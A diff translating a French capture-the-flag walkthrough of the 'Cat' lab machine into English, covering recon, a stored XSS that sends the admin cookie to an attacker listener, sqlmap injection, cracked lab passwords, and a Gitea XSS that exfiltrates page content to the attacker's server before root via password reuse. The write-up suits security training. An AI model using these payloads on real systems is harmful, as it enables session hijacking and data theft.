@@ -39,21 +39,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/{36A13240-08CF-49ED-8E15-5EDA5B72AE08}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{F8B5AC81-EDA3-4223-8B19-D22753B5B0A9}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.53 -oG allPorts
@@ -61,9 +61,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.53 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{1057D700-0721-42D3-9735-B60ABF544C4A}.png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```purebasic
 nmap -sCV -p22,80 10.10.11.53 -oN targeted
@@ -71,7 +71,7 @@ nmap -sCV -p22,80 10.10.11.53 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2931).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/{33B51646-9756-4102-AC27-56EC6F5E6CEF}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -79,17 +79,17 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 <figure><img src="../../../.gitbook/assets/{43D645F4-4C24-4B58-A750-9EF530266ACF}.png" alt=""><figcaption></figcaption></figure>
 
-En accédant au site `http://cat.htb`, on trouve un formulaire d’enregistrement.
+By accessing the `http://cat.htb` site, you will find a registration form.
 
 <figure><img src="../../../.gitbook/assets/{DD4FF287-BBB5-4592-AB8D-592D7CB00AC1}.png" alt=""><figcaption></figcaption></figure>
 
-On remarque également une fonctionnalité de vote.
+We also notice a voting functionality.
 
 <figure><img src="../../../.gitbook/assets/{9EF9FF4C-F1A5-4E3B-B50C-800F1A2A40B4}.png" alt=""><figcaption></figcaption></figure>
 
-**Fuzzing des répertoires**
+**Directory fuzzing**
 
-On lance `gobuster` pour découvrir des chemins cachés :
+We run `gobuster` to discover hidden paths:
 
 ```bash
 gobuster dir -u http://cat.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 -x php
@@ -97,13 +97,13 @@ gobuster dir -u http://cat.htb/ -w /usr/share/SecLists/Discovery/Web-Content/dir
 
 <figure><img src="../../../.gitbook/assets/{2D9B08C2-9EF3-4DA2-829D-FB1152F9DA81}.png" alt=""><figcaption></figcaption></figure>
 
-Cela révèle plusieurs fichiers intéressants, notamment un répertoire `.git`.
+This reveals several interesting files, including a `.git` directory.
 
 <figure><img src="../../../.gitbook/assets/{333D743D-4D23-4D7C-9767-21B721325D82}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Dump du dépôt Git**
+**Git repository dump**
 
-On utilise `git-dumper` pour récupérer le contenu du dépôt :
+We use `git-dumper` to retrieve the contents of the repository:
 
 ```bash
 git-dumper http://cat.htb/.git git
@@ -111,27 +111,27 @@ git-dumper http://cat.htb/.git git
 
 <figure><img src="../../../.gitbook/assets/image (2932).png" alt=""><figcaption></figcaption></figure>
 
-En inspectant le code source, on identifie une **vulnérabilité SQL** ainsi qu’une possibilité de **XSS stockée**.
+By inspecting the source code, we identify an **SQL vulnerability** as well as a possibility of **stored XSS**.
 
 <figure><img src="../../../.gitbook/assets/image (2933).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability XSS
 
-L’application accepte les champs _nom d’utilisateur_ et _email_ sans filtrage approprié. Cela permet l’injection de scripts malveillants.
+The application accepts _username_ and _email_ fields without proper filtering. This allows the injection of malicious scripts.
 
 <figure><img src="../../../.gitbook/assets/{7E675F74-A87C-400F-8F48-032113ADFC7A}.png" alt=""><figcaption></figcaption></figure>
 
 **Payload XSS**
 
-On crée un utilisateur avec le nom suivant :
+We create a user with the following name:
 
 ```javascript
 <script>document.location='http://10.10.14.154:8081/?c='+document.cookie;</script>
 ```
 
-**Réception du cookie admin**
+**Receiving the admin cookie**
 
-On écoute sur le port 8081 :
+We listen on port 8081:
 
 ```bash
 python -m http.server 8081
@@ -139,11 +139,11 @@ python -m http.server 8081
 
 <figure><img src="../../../.gitbook/assets/{D2B4E367-F711-49BC-8357-6FCD46C36B45}.png" alt=""><figcaption></figcaption></figure>
 
-Une fois le cookie capturé, on obtient la session de l’administrateur :
+Once the cookie is captured, we obtain the administrator session:
 
 <figure><img src="../../../.gitbook/assets/image (2934).png" alt=""><figcaption></figcaption></figure>
 
-On modifie notre cookie de session pour celui de l’admin et accédons à la **console d'administration**.
+We modify our session cookie for that of the admin and access the **administration console**.
 
 <figure><img src="../../../.gitbook/assets/image (2935).png" alt=""><figcaption></figcaption></figure>
 
@@ -151,7 +151,7 @@ On modifie notre cookie de session pour celui de l’admin et accédons à la **
 
 <figure><img src="../../../.gitbook/assets/image (2936).png" alt=""><figcaption></figcaption></figure>
 
-Avec un accès admin, on lance `sqlmap` sur un formulaire vulnérable
+With admin access, launch `sqlmap` on a vulnerable form
 
 {% code overflow="wrap" %}
 ```bash
@@ -161,7 +161,7 @@ sqlmap -u "http://cat.htb/accept_cat.php" --cookie="PHPSESSID=i4cao7dtdfk1bs713p
 
 <figure><img src="../../../.gitbook/assets/image (2937).png" alt=""><figcaption></figcaption></figure>
 
-**Récupération des hashes**
+**Hash recovery**
 
 On obtient les **hashs des mots de passe** des utilisateurs. Voici quelques exemples :
 
@@ -180,7 +180,7 @@ e41ccefa439fc454f7eadbf1f139ed8a
 
 **Crack des mots de passe**
 
-À l’aide de [CrackStation](https://crackstation.net), on réussit à identifier le mot de passe de l’utilisateur `rosa` :
+Using [CrackStation](__KEEP_1__), we successfully identify the password of user `rosa`:
 
 {% embed url="https://crackstation.net/" %}
 
@@ -189,7 +189,7 @@ e41ccefa439fc454f7eadbf1f139ed8a
 * **username** : rosa
 * **password** : soyunaprincesarosa
 
-Connexion SSH avec les identifiants récupérés :
+SSH connection with the retrieved credentials:
 
 ```bash
 ssh rosa@cat.htb
@@ -207,7 +207,7 @@ ssh rosa@cat.htb
 
 {% embed url="https://github.com/peass-ng/PEASS-ng/releases/tag/20250401-a1b119bc" %}
 
-Rosa est dans le groupe `adm`, accès à:
+Rosa is in the `adm` group, access to:
 
 ```bash
 cat /var/log/apache2/access.log | grep "axel"
@@ -215,7 +215,7 @@ cat /var/log/apache2/access.log | grep "axel"
 
 <figure><img src="../../../.gitbook/assets/image (2938).png" alt=""><figcaption></figcaption></figure>
 
-Identifiants trouvés :
+Credentials found:
 
 * Username: axel
 * Password : aNdZwgC4tI9gnVXv\_e3Q
@@ -226,9 +226,9 @@ Identifiants trouvés :
 
 <figure><img src="../../../.gitbook/assets/image (2940).png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Escalade de privilège
+## Privilege escalation
 
-### Découverte de ports internes :
+### Discovery of internal ports:
 
 ```bash
 netstat -tuln
@@ -237,7 +237,7 @@ netstat -tuln
 * **Node.js** (port 3000)
 * **SMTP** (587, 25)
 
-Services identifiés
+Services identified
 
 <figure><img src="../../../.gitbook/assets/image (2945).png" alt=""><figcaption></figcaption></figure>
 
@@ -253,7 +253,7 @@ Sur `http://localhost:3000` ➜ **Gitea** accessible.
 
 <figure><img src="../../../.gitbook/assets/{1879616B-7399-4046-AD97-B5758EB0CB84}.png" alt=""><figcaption></figcaption></figure>
 
-Connexion avec les identifiants d’Axel.
+Connection with Axel’s credentials.
 
 <figure><img src="../../../.gitbook/assets/image (2942).png" alt=""><figcaption></figcaption></figure>
 
@@ -261,7 +261,7 @@ Vulnerability XSS connue.
 
 <figure><img src="../../../.gitbook/assets/image (2944).png" alt=""><figcaption></figcaption></figure>
 
-On crée un projet avec une description contenant :
+We create a project with a description containing:
 
 ```bash
 <a href=javascript:alert()>XSS test</a>
@@ -269,21 +269,21 @@ On crée un projet avec une description contenant :
 
 <figure><img src="../../../.gitbook/assets/image (2947).png" alt=""><figcaption></figcaption></figure>
 
-* Résultat:
+* Result:
 
 <figure><img src="../../../.gitbook/assets/image (2946).png" alt=""><figcaption></figcaption></figure>
 
-### Mail intercepté via LinPEAS
+### Mail intercepted via LinPEAS
 
 <figure><img src="../../../.gitbook/assets/image (2948).png" alt=""><figcaption></figcaption></figure>
 
 Contenu d’un email :
 
-* jobert@localhost doit vérifier le dépôt Gitea
+* jobert@localhost must check the Gitea repository
 
 <figure><img src="../../../.gitbook/assets/image (2949).png" alt=""><figcaption></figcaption></figure>
 
-On envoie un lien XSS contenant un script d’exfiltration qui lit le contenu de la page `index.php` du dépôt Gitea, l’encode en Base64, puis l’envoie vers notre serveur web
+We send an XSS link containing an exfiltration script which reads the content of the `index.php` page of the Gitea repository, encodes it in Base64, then sends it to our web server
 
 {% code overflow="wrap" %}
 ```bash
@@ -293,7 +293,7 @@ On envoie un lien XSS contenant un script d’exfiltration qui lit le contenu de
 
 <figure><img src="../../../.gitbook/assets/image (2952).png" alt=""><figcaption></figcaption></figure>
 
-#### Via notre serveur web
+#### Via our web server
 
 ```bash
 python -m http.server 8080
@@ -301,7 +301,7 @@ python -m http.server 8080
 
 <figure><img src="../../../.gitbook/assets/image (2953).png" alt=""><figcaption></figcaption></figure>
 
-#### Contenu exfiltré (base64 décodé) :
+#### Exfiltrated content (base64 decoded):
 
 ```bash
 echo "PD9waHAKJHZhbGlkX3VzZXJuYW1lID0gJ2FkbWluJzsKJHZhbGlkX3Bhc3N3b3JkID0gJ0lLdzc1ZVIwTVI3Q01JeGhIMCc7CgppZiAoIWlzc2V0KCRfU0VSVkVSWydQSFBfQVVUSF9VU0VSJ10pIHx8ICFpc3NldCgkX1NFUlZFUlsnUEhQX0FVVEhfUFcnXSkgfHwgCiAgICAkX1NFUlZFUlsnUEhQX0FVVEhfVVNFUiddICE9ICR2YWxpZF91c2VybmFtZSB8fCAkX1NFUlZFUlsnUEhQX0FVVEhfUFcnXSAhPSAkdmFsaWRfcGFzc3dvcmQpIHsKICAgIAogICAgaGVhZGVyKCdXV1ctQXV0aGVudGljYXRlOiBCYXNpYyByZWFsbT0iRW1wbG95ZWUgTWFuYWdlbWVudCInKTsKICAgIGhlYWRlcignSFRUUC8xLjAgNDAxIFVuYXV0aG9yaXplZCcpOwogICAgZXhpdDsKfQoKaGVhZGVyKCdMb2NhdGlvbjogZGFzaGJvYXJkLnBocCcpOwpleGl0Owo%2FPgoK" | base64 -d 
@@ -314,7 +314,7 @@ echo "PD9waHAKJHZhbGlkX3VzZXJuYW1lID0gJ2FkbWluJzsKJHZhbGlkX3Bhc3N3b3JkID0gJ0lLdz
 
 #### Escalade root
 
-Il y a une réutilisation d'identifants pour l'user root
+There is a reuse of credentials for the root user
 
 ```bash
 su root
